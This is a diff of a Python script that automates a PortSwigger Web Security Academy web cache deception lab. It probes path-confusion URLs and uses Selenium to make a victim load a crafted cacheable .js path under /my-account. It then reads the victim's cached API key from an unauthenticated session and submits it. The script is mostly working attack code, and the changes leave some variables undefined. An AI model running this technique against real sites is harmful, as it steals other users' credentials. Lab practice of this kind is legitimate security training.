@@ -8,7 +8,7 @@ from rich.markup import escape
 from rich.panel import Panel
 from rich.rule import Rule
 
-from LAB1_selenium import main as start_selenium
+from LAB_selenium import main as start_selenium
 
 console = Console()
 
@@ -169,8 +169,10 @@ def get_max_age(response):
                 return int(value)
     return None
 
+global_api_keys=[]
 def print_api_key_div(label, response):
     api_keys = get_api_key_values(response.text)
+    global_api_keys=api_keys
     found = has_api_key_div(response.text)
     result = "[bold green]FOUND[/]" if found else "[bold red]NOT FOUND[/]"
     console.print(f"  {label:<22} Matching API-key <div>: {result}")
@@ -234,189 +236,191 @@ lab_id = sys.argv[1].strip()
 base_url = f"https://{lab_id}.web-security-academy.net"
 
 session = requests.Session()
-print_step("INITIAL REQUEST", f"GET {base_url}/")
-response = get_with_cache_retry(
-    session,
-    base_url + "/",
-    "Home page",
-    retry_on_miss=False,
-)
+TEST = False
 
-time.sleep(2)
+if TEST:
+    print_step("INITIAL REQUEST", f"GET {base_url}/")
+    response = get_with_cache_retry(
+        session,
+        base_url + "/",
+        "Home page",
+        retry_on_miss=False,
+    )
 
-if response.status_code != 200:
-    print_step("STOP", f"Initial request to {base_url}/ returned HTTP {response.status_code}. EXITING...")
-    sys.exit(1)
+    time.sleep(2)
 
-print_step("BEFORE LOGIN", f"GET {base_url}/my-account")
-response = get_with_cache_retry(
-    session,
-    base_url + "/my-account",
-    "Account before login",
-    retry_on_miss=False,
-)
-console.print(f"  {'Redirect':<22} {response.headers.get('Location', 'none')}")
+    if response.status_code != 200:
+        print_step("STOP", f"Initial request to {base_url}/ returned HTTP {response.status_code}. EXITING...")
+        sys.exit(1)
 
-time.sleep(2)
+    print_step("BEFORE LOGIN", f"GET {base_url}/my-account")
+    response = get_with_cache_retry(
+        session,
+        base_url + "/my-account",
+        "Account before login",
+        retry_on_miss=False,
+    )
+    console.print(f"  {'Redirect':<22} {response.headers.get('Location', 'none')}")
 
-print_step("LOGIN PAGE", f"GET {base_url}/login")
-login_page = get_with_cache_retry(
-    session,
-    base_url + "/login",
-    "Login page",
-    allow_redirects=True,
-    retry_on_miss=False,
-)
+    time.sleep(2)
 
-time.sleep(2)
+    print_step("LOGIN PAGE", f"GET {base_url}/login")
+    login_page = get_with_cache_retry(
+        session,
+        base_url + "/login",
+        "Login page",
+        allow_redirects=True,
+        retry_on_miss=False,
+    )
 
-if login_page.status_code >= 400:
-    print_step("LOGIN ERROR", "Could not load the login form.")
-    console.print(login_page.text[:1000], markup=False)
-    sys.exit(1)
+    time.sleep(2)
 
-csrf_token = get_csrf_token(login_page.text)
-if not csrf_token:
-    print_step("LOGIN ERROR", "No CSRF token was found in the login form.")
-    sys.exit(1)
+    if login_page.status_code >= 400:
+        print_step("LOGIN ERROR", "Could not load the login form.")
+        console.print(login_page.text[:1000], markup=False)
+        sys.exit(1)
 
-payload = {
-    "username": "wiener",
-    "password": "peter",
-    "csrf": csrf_token,
-}
+    csrf_token = get_csrf_token(login_page.text)
+    if not csrf_token:
+        print_step("LOGIN ERROR", "No CSRF token was found in the login form.")
+        sys.exit(1)
 
-response = session.post(
-    base_url + "/login",
-    data=payload,
-    timeout=15,
-    allow_redirects=False,
-)
+    payload = {
+        "username": "wiener",
+        "password": "peter",
+        "csrf": csrf_token,
+    }
 
-time.sleep(2)
+    response = session.post(
+        base_url + "/login",
+        data=payload,
+        timeout=15,
+        allow_redirects=False,
+    )
 
-print_step("LOGIN", f"POST {base_url}/login")
-print_status("Login", response)
-console.print(f"  {'Redirect':<22} {response.headers.get('Location', 'none')}")
+    time.sleep(2)
 
-time.sleep(2)
+    print_step("LOGIN", f"POST {base_url}/login")
+    print_status("Login", response)
+    console.print(f"  {'Redirect':<22} {response.headers.get('Location', 'none')}")
 
-if response.status_code >= 400:
-    print_step("LOGIN ERROR", "Server response body (first 1000 characters):")
-    console.print(response.text[:1000], markup=False)
-    sys.exit(1)
+    time.sleep(2)
 
-response = get_with_cache_retry(
-    session,
-    base_url + "/my-account",
-    "GET /my-account",
-    retry_on_miss=False,
-)
+    if response.status_code >= 400:
+        print_step("LOGIN ERROR", "Server response body (first 1000 characters):")
+        console.print(response.text[:1000], markup=False)
+        sys.exit(1)
 
-time.sleep(2)
+    response = get_with_cache_retry(
+        session,
+        base_url + "/my-account",
+        "GET /my-account",
+        retry_on_miss=False,
+    )
 
-if response.status_code != 200:
-    print_step("STOP", f"Account page redirected to {response.headers.get('Location', 'unknown')}.")
-    sys.exit(1)
+    time.sleep(2)
 
-print_step("AUTHENTICATED ACCOUNT", f"GET {base_url}/my-account")
-print_api_key_div("GET /my-account", response)
+    if response.status_code != 200:
+        print_step("STOP", f"Account page redirected to {response.headers.get('Location', 'unknown')}.")
+        sys.exit(1)
 
-path_without_extension = "/my-account/abc"
-url_without_extension = base_url + path_without_extension
-print_step("ADDING NON-EXISTENT SEGMENT", f"GET {url_without_extension}")
-response = get_with_cache_retry(
-    session,
-    url_without_extension,
-    path_without_extension,
-    retry_on_miss=False,
-)
-print_api_key_div(path_without_extension, response)
+    print_step("AUTHENTICATED ACCOUNT", f"GET {base_url}/my-account")
+    print_api_key_div("GET /my-account", response)
 
-time.sleep(2)
+    path_without_extension = "/my-account/abc"
+    url_without_extension = base_url + path_without_extension
+    print_step("ADDING NON-EXISTENT SEGMENT", f"GET {url_without_extension}")
+    response = get_with_cache_retry(
+        session,
+        url_without_extension,
+        path_without_extension,
+        retry_on_miss=False,
+    )
+    print_api_key_div(path_without_extension, response)
 
-path_with_extension = path_without_extension + ".css"
-url_with_extension = base_url + path_with_extension
-print_step(
-    "ADDING STATIC EXTENSION",
-    f"URL updated:\n{url_without_extension}\n-> {url_with_extension}",
-)
-response = get_with_cache_retry(
-    session,
-    url_with_extension,
-    path_with_extension,
-    show_api_key=True,
-)
+    time.sleep(2)
 
-time.sleep(2)
+    path_with_extension = path_without_extension + ".css"
+    url_with_extension = base_url + path_with_extension
+    print_step(
+        "ADDING STATIC EXTENSION",
+        f"URL updated:\n{url_without_extension}\n-> {url_with_extension}",
+    )
+    response = get_with_cache_retry(
+        session,
+        url_with_extension,
+        path_with_extension,
+        show_api_key=True,
+    )
 
-api_keys = get_api_key_values(response.text)
-check_fresh_client(
-    url_with_extension,
-    api_keys[0] if api_keys else None,
-)
+    time.sleep(2)
 
-print_cache_exposure(url_with_extension, response)
+    api_keys = get_api_key_values(response.text)
+    check_fresh_client(
+        url_with_extension,
+        api_keys[0] if api_keys else None,
+    )
+
+    print_cache_exposure(url_with_extension, response)
+
+    cache_status = response.headers.get("X-Cache", "").strip()
+    cache_max_age = get_max_age(response)
 
 time.sleep(2)
 
 ############################
-# TIME TO DELIVER THE EXPLOIT
+# TIME TO DELIVER THE EXPLOIT - AND CHECK THE ACCESS LOG
 ############################
-
-cache_status = response.headers.get("X-Cache", "").strip()
-cache_max_age = get_max_age(response)
 for i in range(0, 120):
-    if cache_status.casefold().startswith("hit") and cache_max_age is not None:
-        # generate a new uuid for the next request to avoid hitting the cache again
-        uuid = str(int(time.time() * 1000))
-        caching_path = "/my-account" + "/carlito" + uuid + ".js"
-        page_to_be_cached = base_url + caching_path
-        print("\n\n\t\t[*] The page to be cached is: ", page_to_be_cached, "\n\n")
-        if(start_selenium(lab_id, uuid, page_to_be_cached) == 1):
+    # generate a new uuid for the next request to avoid hitting the cache again
+    uuid = str(int(time.time() * 1000))
+    caching_path = "/my-account" + "/carlito" + uuid + ".js"
+    page_to_be_cached = base_url + caching_path
+    print("\n\n\t\t[*] The page to be cached is: ", page_to_be_cached, "\n\n")
+    if(start_selenium(1, lab_id, uuid, page_to_be_cached) == 1):
+        print_step(
+            "SELENIUM AUTOMATION",
+            "Successfully completed the exploit delivery.",
+        )
+
+        # time_to_wait = cache_max_age - 10 + i
+        time_to_wait = i
+        ## trovata una key dopo circa 49 secondi totali, da verificare
+
+        print_step(
+            "WAITING FOR CACHE EXPOSURE",
+            f"Waiting for {time_to_wait} seconds to let the victim cache the page {page_to_be_cached} .",
+        )
+
+        time.sleep(time_to_wait)
+        print("now it's " + time.strftime("%Y-%m-%d %H:%M:%S", time.localtime()))
+
+        new_void_session = requests.Session()
+        print_step(
+            "CHECKING CACHE EXPOSURE",
+            f"GET {page_to_be_cached} to check if the API key is exposed in the cached response.",
+        )
+
+        response = get_with_cache_retry(
+            new_void_session,
+            page_to_be_cached,
+            caching_path,
+            show_api_key=True,
+            retry_on_miss=False,
+        )
+
+        if response.status_code == 200: #and has_api_key_div(response.text):
             print_step(
-                "SELENIUM AUTOMATION",
-                "Successfully completed the exploit delivery.",
+                "CACHE EXPOSURE CONFIRMED",
+                f"API key is exposed in the cached response for {page_to_be_cached}.",
             )
-
-            # time_to_wait = cache_max_age - 10 + i
-            time_to_wait = i
-            ## trovata una key dopo circa 49 secondi totali, da verificare
-
-            print_step(
-                "WAITING FOR CACHE EXPOSURE",
-                f"Waiting for {time_to_wait} seconds to let the victim cache the page {page_to_be_cached} .",
-            )
-
-            time.sleep(time_to_wait)
-            print("now it's " + time.strftime("%Y-%m-%d %H:%M:%S", time.localtime()))
-
-            new_void_session = requests.Session()
-            print_step(
-                "CHECKING CACHE EXPOSURE",
-                f"GET {page_to_be_cached} to check if the API key is exposed in the cached response.",
-            )
-
-            response = get_with_cache_retry(
-                new_void_session,
-                page_to_be_cached,
-                caching_path,
-                show_api_key=True,
-                retry_on_miss=False,
-            )
-
-            if response.status_code == 200: #and has_api_key_div(response.text):
-                print_step(
-                    "CACHE EXPOSURE CONFIRMED",
-                    f"API key is exposed in the cached response for {page_to_be_cached}.",
-                )
-                time.sleep(10)
-                break
-        else:
-            print_step(
-                "SELENIUM AUTOMATION",
-                "Failed to complete.",
-            )
+            api_keys = get_api_key_values(response.text)
+            break
+    else:
+        print_step(
+            "SELENIUM AUTOMATION",
+            "Failed to complete.",
+        )
 
     print_step("RETRYING WITHIN CACHE LIFETIME with i=" + str(i), f"GET {url_with_extension} to check if the cache is still valid.")
     time.sleep(5)
@@ -428,4 +432,4 @@ for i in range(0, 120):
 
 print_step("SUBMITTING THE LAB", f"Submitting the lab with the discovered API key {api_keys[0]} to check if the exploit was successful.")
 
-start_selenium(lab_id, exploit=False, soluzione=api_keys[0] if api_keys else "")
+start_selenium(1, lab_id, exploit=False, soluzione=api_keys[0] if api_keys else "")
